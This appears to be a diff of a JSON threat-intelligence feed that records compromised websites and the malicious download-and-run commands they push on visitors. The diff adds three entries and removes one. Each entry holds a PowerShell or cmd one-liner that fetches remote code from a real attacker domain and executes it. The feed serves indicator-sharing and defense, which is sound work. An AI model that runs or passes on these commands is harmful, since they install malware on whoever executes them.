@@ -1,5 +1,82 @@
 [
   {
+    "UrlDomain": "alexiayourpalmbeachrealtor.com",
+    "DeliveryUrl": [
+      "hotelcapodistella-elba.com"
+    ],
+    "PayloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "132.148.217.151"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmx6a80qj0be40omluvbnozja",
+    "ScannedAt": "2026-12-02T15:29:54.409000+00:00"
+  },
+  {
+    "UrlDomain": "whitedoorstudio.com",
+    "DeliveryUrl": [
+      "browse-gh-codes.beer",
+      "base.gateway.tenderly.co"
+    ],
+    "PayloadUrl": [
+      "https://browse-gh-codes.beer/d09ec5f7a0c07923"
+    ],
+    "IP": [
+      "95.142.78.113"
+    ],
+    "Related": [
+      {
+        "Value": "https://base.gateway.tenderly.co",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browse-gh-codes.beer/d09ec5f7a0c07923'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browse-gh-codes.beer/d09ec5f7a0c07923"
+    ],
+    "ReportId": "cmx69bmwg0b1n0omlgc5bu5ue",
+    "ScannedAt": "2026-12-02T15:04:43.504000+00:00"
+  },
+  {
+    "UrlDomain": "fifthrock.in",
+    "DeliveryUrl": [
+      "hotelcapodistella-elba.com"
+    ],
+    "PayloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "92.249.46.81"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://hotelcapodistella-elba.com/KpV",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmx699vbc0ay90oml3g7qsnck",
+    "ScannedAt": "2026-12-02T15:03:21.081000+00:00"
+  },
+  {
     "UrlDomain": "stagingatria.dreamhosters.com",
     "DeliveryUrl": [
       "browse-gh-codes.beer",
@@ -8952,24 +9029,5 @@
     ],
     "ReportId": "cmwzd6ocn0ith0omltr54b6zu",
     "ScannedAt": "2026-11-27T19:18:27.332000+00:00"
-  },
-  {
-    "UrlDomain": "aispar.africa",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/122c9ed39540c827"
-    ],
-    "IP": [
-      "102.212.247.147"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/122c9ed39540c827')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/122c9ed39540c827"
-    ],
-    "ReportId": "cmwz4gsnv0iq30omlwd650f6z",
-    "ScannedAt": "2026-11-27T15:14:22.926000+00:00"
   }
 ]
